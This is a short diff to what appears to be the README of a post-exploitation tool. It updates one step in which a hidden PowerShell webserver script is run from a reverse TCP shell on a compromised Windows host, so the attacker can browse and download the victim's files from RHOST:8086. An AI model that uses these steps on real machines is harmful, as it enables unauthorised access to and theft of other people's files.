@@ -57,7 +57,7 @@
 
    3º - Now remote execute webserver using the reverse tcp shell prompt (handler)<br />
 
-        [SKYNET] C:\Users\pedro\Desktop> powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3
+        [SKYNET] C:\Users\pedro\Desktop> powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3 -SEnum True
 
    4º - In attacker PC access **`'http://RHOST:8086/'`** (web browser) to read/browse/download files.<br />
 
